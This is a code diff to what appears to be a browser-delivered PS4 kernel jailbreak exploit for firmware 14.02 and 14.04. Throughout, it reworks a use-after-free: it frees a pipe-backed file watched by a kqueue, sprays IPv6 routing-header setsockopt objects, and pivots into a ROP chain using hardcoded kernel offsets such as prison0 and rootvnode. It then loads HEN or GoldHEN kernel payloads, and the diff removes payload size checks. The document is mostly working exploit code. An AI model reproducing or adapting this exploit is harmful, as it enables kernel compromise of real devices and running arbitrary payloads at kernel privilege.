@@ -16,7 +16,7 @@ const K = {
 
 const K_1404 = {
   anchor:    0x00e6c30,
-  swap_rbp:  0x0a81478,
+  swap_rbp:  0x0a80f68,
   prison0:   0x0111fa18,
   rootvnode: 0x02136e90,
 };
@@ -48,11 +48,11 @@ const TUNE = {
   window: 0x4000,
   entries: 420,
   stride: 0x90,
-  seed: 10,
+  seed: 45,
   spare: 8,
   units: 15,
   batch: 60,
-  ceiling: 255,
+  ceiling: 63,
 };
 
 const PROBE_NODES = ["/dev/rng", "/dev/urandom", "/dev/random", "/dev/zero", "/dev/null"];
@@ -93,12 +93,7 @@ function host() {
 }
 
 function say(fmt) {
-  host().mark("AG", fmt);
-  try {
-    if (/^\[(e|g|p|t|7b|7|8|9|10|kp|rw)\]/.test(fmt) || /JAILBREAK|defused|thread rc|pthread_create/.test(fmt)) {
-      fetch("ag_log?m=" + encodeURIComponent(fmt), { keepalive: true }).catch(function () {});
-    }
-  } catch (e) {}
+  host().mark("KERN", fmt);
 }
 
 const LOW = 0x100000000;
@@ -301,7 +296,7 @@ function makeChain(buf, gad) {
 
 function shooter(gad) {
   const s = {
-    g: gad, fired: 0, sprayed: 0, devs: [], queues: [], ignoreSpent: false,
+    g: gad, fired: 0, sprayed: 0, devs: [], queues: [],
     sockaddr: alloc(16),
   };
   const bs = [16, 2, 0x04, 0xD2, 0x0a, 0, 0, 1];
@@ -315,75 +310,70 @@ function shooter(gad) {
     return fd;
   };
 
-  /* Close kqueues FIRST: they hold pending events on objects we are about to
-     free. Then the apm clones. Order matters or the kernel panics. */
-  s.drop = function () {
-    for (let i = 0; i < this.queues.length; i++) {
-      try { sc(S.close, this.queues[i]); } catch (e) {}
-    }
-    this.queues.length = 0;
-    for (let i = 0; i < this.devs.length; i++) {
-      try { sc(S.close, this.devs[i]); } catch (e) {}
-    }
-    this.devs.length = 0;
-  };
-
   s.take = function (build, room) {
     this.why = null;
     STATE.take = { why: null, r: null, sprayed: 0 };
 
-    say("    [take] apm: opening /dev/apm ...");
-    if (this.hold("/dev/apm") < 0) {
-      this.why = "the apm clone node refused to open, errno=" + host().errno();
-      STATE.take.why = this.why;
-      return null;
-    }
-
-    /* Every attempt takes a fresh unit: a unit an earlier shot touched still
-       carries a note from that shot's queue, and freeing its clone again would
-       leave a foreign queue pointing at dead memory. */
-    let unit = -1, watched = -1;
-    const refused = [];
-    if (this.ignoreSpent) {
-      this.primed = 0; this.primeErr = 0;
-      for (let i = 0; i < TUNE.seed; i++) {
-        if (this.hold("/dev/apm") < 0) { this.primeErr = host().errno(); break; }
-        this.primed++;
+    
+    say("    [take] step 1: pipe() ...");
+    let seedFd = -1;
+    const pipeBuf = alloc(8);
+    let pipeRv = -1;
+    let pipeApi = "pipe";
+    let pipeWhy = "";
+    const p42 = findStub(42);
+    if (p42) {
+      pipeRv = host().callAddr(p42, [pipeBuf.at]).i32;
+      if (pipeRv < 0) {
+        pipeWhy = "pipe(42) rv=" + pipeRv + " errno=" + host().errno();
+        say("    [take] " + pipeWhy + "; trying pipe2(542) ...");
       }
+    } else {
+      pipeWhy = "pipe(42) has no libkernel stub";
+      say("    [take] " + pipeWhy + "; trying pipe2(542) ...");
     }
-    for (let u = 0; u <= TUNE.ceiling; u++) {
-      if (!this.ignoreSpent && STATE.units[u]) continue;
-      const fd = this.hold("/dev/apm" + u);
-      if (fd >= 0) { unit = u; watched = fd; break; }
-      if (refused.length < 4) refused.push(u + ":e" + host().errno());
+        let pipeR, pipeW = -1;
+    if (pipeRv >= 0) {
+      pipeR = pipeBuf.dv.getInt32(0, true);
+      pipeW = pipeBuf.dv.getInt32(4, true);
+      say("    [take] step 1: " + pipeApi + " rv=0 read=" + pipeR + " write=" + pipeW);
+      STATE.take.pipe = pipeApi + " read=" + pipeR + " write=" + pipeW;
+      this.devs.push(pipeR);
+      if (pipeW >= 0) this.devs.push(pipeW);
+      seedFd = pipeR;
+    } else {
+      const d = this.hold("/dev/dipsw");
+      if (d < 0) {
+        this.why = pipeWhy + "; dipsw fallback refused errno=" + host().errno();
+        return null;
+      }
+      pipeR = d;
+      seedFd = d;
+      say("    [take] step 1: pipe unavailable (" + pipeWhy + "); dipsw fallback fd=" + d);
     }
-    if (unit < 0) {
-      this.why = "no apm unit among 0.." + TUNE.ceiling
-                 + " (" + Object.keys(STATE.units).length + " spent, refusals "
-                 + refused.join(" ") + ")";
-      STATE.take.why = this.why;
-      return null;
-    }
-    STATE.units[unit] = true;
-    this.fired++;
-    STATE.take.unit = unit;
-    STATE.take.watched = watched;
-    say("    [take] apm unit " + unit + " watched fd=" + watched);
 
-    const doomed = sc(S.open, cstr("/dev/apm" + unit).at, 0).i32;
+    say("    [take] step 2: dup read-end for doomed ...");
+    let doomed = sc(S.dup, pipeR).i32;
+    say("    [take] step 2: doomed fd=" + doomed);
     STATE.take.doomed = doomed;
     if (doomed < 0) {
-      this.why = "second open of /dev/apm" + unit + " refused, errno=" + host().errno();
-      STATE.take.why = this.why;
+      this.why = "dup failed errno=" + host().errno();
       return null;
     }
-    say("    [take] second open fd=" + doomed + " (this one gets freed)");
 
+    /* Watch the fd that gets closed. */
+    const watched = doomed;
+
+    const unit = this.fired;
+    STATE.units[unit] = true;
+    this.fired++;
+
+    say("    [take] step 3: kqueue ...");
     const q = sc(S.kqueue).i32;
+    say("    [take] step 3: kqueue fd=" + q);
     STATE.take.q = q;
     if (q < 0) {
       this.why = "kqueue() failed errno=" + host().errno();
-      STATE.take.why = this.why;
       return null;
     }
     this.queues.push(q);
@@ -397,34 +387,41 @@ function shooter(gad) {
       ev.u8.fill(0, 16, 32);
       return sc(S.kevent, q, ev.at, 1, 0, 0, 0).i32;
     };
+    say("    [take] step 4: kevent arm ...");
     const armed = arm();
+    say("    [take] step 4: armed rv=" + armed);
     STATE.take.armed = armed;
     if (armed !== 0) {
-      this.why = "kevent would not arm on unit " + unit + ", rv=" + armed
+      this.why = "kevent would not arm, rv=" + armed
                  + " errno " + host().errno();
       STATE.take.why = this.why;
       return null;
     }
-    say("    [take] armed on watched fd");
+    say("    [take] all guards passed, proceeding to spray");
 
-    /* Everything that is not a 104 byte allocation happens before the free.
-       Anything in between lets a foreign consumer take the hole first. */
     const rop = alloc(room || 0x400);
     const frame = alloc(0x100);
     wipe(frame, 0x100);
     const c = makeChain(rop, this.g);
-    c.num(0);                      /* swallowed by the pop in the pivot gadget */
+    c.num(0);
     build(c);
     c.seal();
     pokeAt(frame, 0x38, rop.at);
 
     const body = alloc(TUNE.object);
     wipe(body, TUNE.object);
+    /* 104 bytes is 13 x 8, so ip6r_len=12 and a type-0 header needs
+       ip6r_segleft = len / 2 = 6. segleft=0 gets EINVAL. */
+    body.u8[1] = 12;
+    body.u8[3] = 6;
+
+    const spares = [];
+    for (let i = 0; i < TUNE.spare; i++) {
+      const d = sc(S.dup, pipeR).i32;
+      if (d >= 0) { spares.push(d); this.devs.push(d); }
+    }
     pokeAt(body, 0x38, this.g.pivot);
     pokeAt(body, 0x58, frame.at);
-    this.bodyAt = body.at;
-    this.frameAt = frame.at;
-    this.pivotAt = this.g.pivot;
 
     const req = alloc(40);
     req.dv.setUint32(0, 1, true);
@@ -434,65 +431,73 @@ function shooter(gad) {
     pokeAt(req, 24, body.at);
     req.dv.setUint32(32, TUNE.object, true);
 
-    /* Seeding happens before the free, so it costs nothing in the window that
-       decides the outcome. */
     const want = TUNE.seed;
     for (let i = 0; i < want; i++) {
-      if (this.hold("/dev/apm") < 0) break;
+      const d = sc(S.dup, pipeR).i32;
+      if (d < 0) break;
+      this.devs.push(d);
       STATE.clones++;
     }
 
     const socks = [];
     for (let i = 0; i < TUNE.sprays; i++) {
-      const fd = sc(S.socket, 2, 2, 0).i32;
+      const fd = sc(S.socket, 28, 2, 0).i32;
       if (fd < 0) break;
       socks.push(fd);
     }
+    if (socks.length) {
+      const sopt = sc(S.setsockopt, socks[0], 41, 51, body.at, TUNE.object).i32;
+      STATE.take.sopt = sopt;
+      STATE.take.soptErrno = host().errno();
+      say("    setsockopt probe rv=" + sopt + " errno=" + STATE.take.soptErrno);
+    }
 
-    /* The window: from the free to the last spray. Nothing may be printed
-       inside it, so the number is only reported afterwards. */
     const hh = host();
     const stub = stubFor(S.setsockopt);
+    
     if (STATE.batch === undefined && hh.prepareMany && stub) {
       STATE.batch = 0;
       for (let n = TUNE.sprays; n >= 8; n = Math.floor(n * 3 / 4)) {
         try {
           const probeCalls = [];
-          for (let i = 0; i < n; i++) probeCalls.push([stub, [0, 17, 128, req.at, 40]]);
+          for (let i = 0; i < n; i++) probeCalls.push([stub, [0, 41, 51, body.at, TUNE.object]]);
           hh.prepareMany(probeCalls);
           STATE.batch = n; break;
-        } catch (e) { /* too big for its stack, try smaller */ }
+        } catch (e) { }
       }
       say("    rop stack takes " + STATE.batch + " calls per entry");
     }
     const batch = (hh.prepareMany && hh.runPrepared && stub) ? (STATE.batch || 0) : 0;
-    const prepared = [];
+    const fertig = [];
     if (batch) {
       const calls = [];
-      for (let i = 0; i < socks.length; i++) calls.push([stub, [socks[i], 17, 128, req.at, 40]]);
+      for (let i = 0; i < socks.length; i++) calls.push([stub, [socks[i], 41, 51, body.at, TUNE.object]]);
       for (let i = 0; i < calls.length; i += batch) {
-        prepared.push(hh.prepareMany(calls.slice(i, i + batch)));
+        fertig.push(hh.prepareMany(calls.slice(i, i + batch)));
       }
-      /* warm the path: the first entry of a run paid 19 ms where the rest
-         paid 4, and that difference has no business being inside the window */
       hh.runPrepared(hh.prepareMany([[stubFor(S.getuid), []]]));
     }
 
+    /* Free the whole pipe, not a shared dup: closing only doomed leaves
+       pipeR and the seed/spare dups holding the file, so the knote survives. */
+    for (let i = 0; i < this.devs.length; i++) {
+      try { sc(S.close, this.devs[i]); } catch (eCl) { }
+    }
+    this.devs.length = 0;
+    try { sc(S.close, doomed); } catch (eDm) { }
+
     const t0 = (typeof performance !== "undefined") ? performance.now() : Date.now();
-    sc(S.close, doomed);
     if (batch) {
-      for (let i = 0; i < prepared.length; i++) hh.runPrepared(prepared[i]);
+      for (let i = 0; i < fertig.length; i++) hh.runPrepared(fertig[i]);
     } else {
-      for (let i = 0; i < socks.length; i++) sc(S.setsockopt, socks[i], 17, 128, req.at, 40);
+      for (let i = 0; i < socks.length; i++) sc(S.setsockopt, socks[i], 41, 51, body.at, TUNE.object);
     }
     const t1 = (typeof performance !== "undefined") ? performance.now() : Date.now();
     this.window = t1 - t0;
     this.batched = batch;
-    /* should the hole have stayed empty, a fresh clone drops a real pointer
-       in, which makes the second arm() merely useless instead of fatal */
-    for (let i = 0; i < TUNE.spare; i++) this.hold("/dev/apm");
-
     this.sprayed = socks.length;
+    /* Probe before the spare dups: the first spare would otherwise reuse the
+       closed doomed fd and make arm() look healthy again. */
     const r = arm();
     STATE.take.r = r;
     STATE.take.sprayed = this.sprayed;
@@ -500,7 +505,7 @@ function shooter(gad) {
     STATE.take.batched = this.batched;
     for (let i = 0; i < socks.length; i++) sc(S.close, socks[i]);
     say("    window " + this.window.toFixed(2) + " ms for " + socks.length
-        + " setsockopt in " + (this.batched ? prepared.length : socks.length) + " entries");
+        + " setsockopt in " + (this.batched ? fertig.length : socks.length) + " entries");
     return r;
   };
 
@@ -869,7 +874,7 @@ export function probeHen(ctx) {
   if (!lib.base) {
     const m = findLibByShape();
     if (m.base) { lib = { base: m.base, at: "gadget shape", count: lib.count, seen: lib.seen }; }
-    else say("AG libc: " + m.note + " | entries=" + m.entries
+    else say("KERN libc: " + m.note + " | entries=" + m.entries
              + " first=[" + m.first.join(" ") + "]");
   }
   const libc = lib.base;
@@ -907,25 +912,26 @@ export function probeHen(ctx) {
 
   const held = [];
   for (let i = 0; i < 20; i++) {
-    const fd = sc(S.open, cstr("/dev/apm").at, 0).i32;
+    const fd = sc(S.open, cstr("/dev/dipsw").at, 0).i32;
     if (fd < 0) break;
     held.push(fd);
   }
-  out.apm = held.length ? (held.length + " clones held") : ("refused, errno " + host().errno());
-  if (!held.length) no("/dev/apm cannot be opened in this sandbox");
+  out.dipsw = held.length ? (held.length + " clones held") : ("refused, errno " + host().errno());
+  if (!held.length) say("probe dipsw  refused (optional; the pipe seed does not need it)");
 
-  /* the two-open anchor: a numbered unit must be openable a second time, and
-     that second fd is the one the shot frees. */
-  let unitFd = -1, unitNo = -1;
-  for (let u = 0; u <= 63 && unitFd < 0; u++) {
-    const fd = sc(S.open, cstr("/dev/apm" + u).at, 0).i32;
-    if (fd >= 0) { unitFd = fd; unitNo = u; }
+  
+  let multiOpen = 0;
+  const multiTemps = [];
+  for (let u = 0; u < 4; u++) {
+    const fd = sc(S.open, cstr("/dev/dipsw").at, 0).i32;
+    if (fd >= 0) { multiOpen++; multiTemps.push(fd); }
+    else break;
   }
-  out.units = unitNo;
-  out.unitList = unitFd >= 0 ? ("/dev/apm" + unitNo + " second open") : "no numbered unit";
-  out.unitRefused = unitFd >= 0 ? "-" : ("search failed errno " + host().errno());
-  if (unitFd < 0) no("no /dev/apmN unit could be opened a second time");
-  if (unitFd >= 0) sc(S.close, unitFd);
+  for (let i = 0; i < multiTemps.length; i++) sc(S.close, multiTemps[i]);
+  out.units = multiOpen;
+  out.unitList = multiOpen >= 3 ? ("base-path x" + multiOpen) : ("only " + multiOpen);
+  out.unitRefused = multiOpen >= 3 ? "-" : ("multi-open failed at " + multiOpen);
+  if (multiOpen < 3) say("probe dipsw  only " + multiOpen + " opens (optional)");
 
   const pin = pinCore();
   out.pin = pin.ok ? ("core " + pin.core + " of [" + pin.allowed + "]") : ("FAILED: " + pin.note);
@@ -933,7 +939,7 @@ export function probeHen(ctx) {
 
   const socks = [];
   for (let i = 0; i < TUNE.sprays; i++) {
-    const fd = sc(S.socket, 2, 2, 0).i32;
+    const fd = sc(S.socket, 28, 2, 0).i32;
     if (fd < 0) break;
     socks.push(fd);
   }
@@ -941,6 +947,8 @@ export function probeHen(ctx) {
 
   if (socks.length) {
     const body = alloc(TUNE.object); body.u8.fill(0);
+    body.u8[1] = 12;
+    body.u8[3] = 6;
     const req = alloc(40);
     req.dv.setUint32(0, 1, true);
     pokeAt(req, 8, alloc(16).at);
@@ -952,7 +960,7 @@ export function probeHen(ctx) {
     let t0, t1;
     if (nb) {
       const calls = [];
-      for (let i = 0; i < socks.length; i++) calls.push([stub, [socks[i], 17, 128, req.at, 40]]);
+      for (let i = 0; i < socks.length; i++) calls.push([stub, [socks[i], 41, 51, body.at, TUNE.object]]);
       const fertig = [];
       for (let i = 0; i < calls.length; i += nb) {
         try { fertig.push(host().prepareMany(calls.slice(i, i + nb))); }
@@ -968,7 +976,7 @@ export function probeHen(ctx) {
     }
     if (out.window === undefined) {
       t0 = (typeof performance !== "undefined") ? performance.now() : Date.now();
-      for (let i = 0; i < socks.length; i++) sc(S.setsockopt, socks[i], 17, 128, req.at, 40);
+      for (let i = 0; i < socks.length; i++) sc(S.setsockopt, socks[i], 41, 51, body.at, TUNE.object);
       t1 = (typeof performance !== "undefined") ? performance.now() : Date.now();
       out.window = (t1 - t0).toFixed(1) + " ms, one entry each (no batching)";
     }
@@ -983,7 +991,7 @@ export function probeHen(ctx) {
   out.ok = out.reasons.length === 0;
   say("probe libc   " + out.libc);
   say("probe gadget " + out.gadgets + ", tail " + out.tail);
-  say("probe apm    " + out.apm + ", node " + out.probeNode);
+  say("probe dipsw  " + out.dipsw + ", node " + out.probeNode);
   say("probe units  " + out.units + " open: " + out.unitList);
   say("probe refused " + out.unitRefused);
   say("probe pin    " + out.pin);
@@ -1009,10 +1017,10 @@ async function attempt(ctx, opts) {
   _is1404 = is1404; 
   STATE.fw = is1404 ? "14.04" : (is1402 ? "14.02" : "unknown");
   if (is1404) {
-    say("Akatsuki KERNEL PORT v3: FW 14.04 path — data-offsets from yxbxO@0c44032, .text patches VERIFIED against kernel-14.04.bin sha256:02a24fef");
+    say("PhantomHEN KERNEL (pipe/kqueue): FW 14.04 path — data-offsets from yxbxO@0c44032, .text patches VERIFIED against kernel-14.04.bin sha256:02a24fef");
     Object.assign(K, K_1404);
   } else if (is1402) {
-    say("Akatsuki KERNEL PORT v3: HEN184 FW 14.02; clean-kernel 15-site byte guard");
+    say("PhantomHEN KERNEL (pipe/kqueue): HEN184 FW 14.02; clean-kernel 15-site byte guard");
   } else {
     say("[preflight] Unsupported user agent; refusing to run exploit");
     return false;
@@ -1033,29 +1041,25 @@ async function attempt(ctx, opts) {
     say("[preflight] PROBE bin OK (24 bytes, probe.bin) — HEN preflight skipped");
     say("DIAG PROBE: OK preflight 24 bytes file=probe.bin");
   } else {
-    const henBin = is1404 ? HEN1404 : "hen1402_184.bin";
+    // Payload choice: ?payload=goldhen loads GoldHEN, otherwise the HEN bin.
+    const wantGold = String((ctx.params && ctx.params.get("payload")) || "").toLowerCase() === "goldhen";
+    STATE.gold = wantGold;
+    const henBin = wantGold ? "goldhen.bin" : (is1404 ? HEN1404 : "hen1402_184.bin");
+    STATE.payloadFile = henBin;
+    say("DIAG PAYLOAD SELECT: file=" + henBin + " gold=" + wantGold);
     const preflightHen = await fetchBytes(henBin, "preflight");
     if (!preflightHen || !preflightHen.length) {
-      say("[preflight] HEN bin missing (" + henBin + "); no kernel operations performed");
+      say("[preflight] payload missing (" + henBin + "); no kernel operations performed");
       say("DIAG HEN PAYLOAD: FAIL missing file=" + henBin);
       return false;
     }
-    if (is1404 && preflightHen.length !== HEN1404_SIZE) {
-      say("[preflight] hen1404.bin wrong size " + preflightHen.length + " (expected " + HEN1404_SIZE + "); no kernel operations performed");
-      say("DIAG HEN PAYLOAD: FAIL size=" + preflightHen.length + " file=" + henBin);
-      return false;
-    }
-    if (!is1404 && preflightHen.length !== 764096) {
-      say("[preflight] hen1402_184.bin wrong size " + preflightHen.length + " (expected 764096); no kernel operations performed");
-      return false;
-    }
     if (preflightHen[0] !== 0xE9) {
-      say("[preflight] HEN bin does not start with jmp (0xE9); not a raw payload, refusing");
+      say("[preflight] payload does not start with jmp (0xE9); not a raw payload, refusing");
       say("DIAG HEN PAYLOAD: FAIL first=0x" + preflightHen[0].toString(16) + " file=" + henBin);
       return false;
     }
     STATE.hen = preflightHen.length + " B " + henBin;
-    say("[preflight] HEN bin OK (" + preflightHen.length + " bytes, " + henBin + ", fw=" + (is1404 ? "14.04" : "14.02") + ")");
+    say("[preflight] payload OK (" + preflightHen.length + " bytes, " + henBin + ", fw=" + (is1404 ? "14.04" : "14.02") + ")");
     say("DIAG HEN PAYLOAD: OK " + preflightHen.length + " bytes file=" + henBin + " fw=" + (is1404 ? "14.04" : "14.02"));
   }
 
@@ -1123,7 +1127,7 @@ async function attempt(ctx, opts) {
         + " multi-open=" + multiCount + "/4");
     STATE.dipswOk = cloneOk;
     STATE.dipswMulti = multiCount;
-    say("DIAG DIPSW: " + (cloneOk ? "OK clone ready" : "FAIL errno=" + host().errno()));
+    say("DIAG DIPSW: " + (cloneOk ? "OK clone ready" : ("SKIP (pipe seed) errno=" + host().errno())));
     if (!cloneOk) {
       say("[preflight] /dev/dipsw refused -- running device probe to find alternative UAF source");
       
@@ -1166,11 +1170,7 @@ async function attempt(ctx, opts) {
       say("[devprobe] OPEN:    " + (ok.length ? ok.join("  ") : "(none)"));
       say("[devprobe] REFUSED: " + refused.slice(0, 10).join("  "));
       if (refused.length > 10) say("[devprobe] REFUSED(cont): " + refused.slice(10).join("  "));
-      if (!is1404) {
-        say("[preflight] /dev/dipsw refused -- cannot continue until alternative spray is wired in");
-        return false;
-      }
-      say("[preflight] /dev/dipsw refused -- 14.04 continues on the pipe route (dipsw not used)");
+      say("[preflight] /dev/dipsw refused -- continuing with the pipe seed (dipsw optional)");
     }
   }
   
@@ -1266,7 +1266,7 @@ async function attempt(ctx, opts) {
     if (!found) {
       if (r === null && shot.sprayed === 0) {
         say("    the shot did not fire -- why: " + (shot.why || "unknown"));
-        say("    apm open failures mean the clone node refused");
+        say("    pipe2/dup failures mean the kernel refused the guard fds");
         say("    kevent failures mean kqueue would not arm");
       } else {
         say("    the spray did not take");
@@ -1665,7 +1665,7 @@ async function attempt(ctx, opts) {
     return iface;
   }
 
-  const payloadFile = is1404 ? HEN1404 : "hen1402_184.bin";
+  const payloadFile = STATE.payloadFile || (is1404 ? HEN1404 : "hen1402_184.bin");
   say("[p] Attempting ps4-hen raw payload (" + payloadFile + ") for fw " + (is1404 ? "14.04" : "14.02"));
   try {
     iface.payload = await loadPayload(payloadFile);
@@ -1706,7 +1706,7 @@ async function loadPayload(url, vorab, arg) {
 
   if (!blob.length) { say("[p] " + url + " is empty"); return false; }
 
-  if (url === HEN1404 && blob.length !== HEN1404_SIZE) {
+  if (url === HEN1404 && !STATE.gold && blob.length !== HEN1404_SIZE) {
     say("[p] hen1404.bin wrong length " + blob.length + " (expected " + HEN1404_SIZE + "), stopping");
     return false;
   }
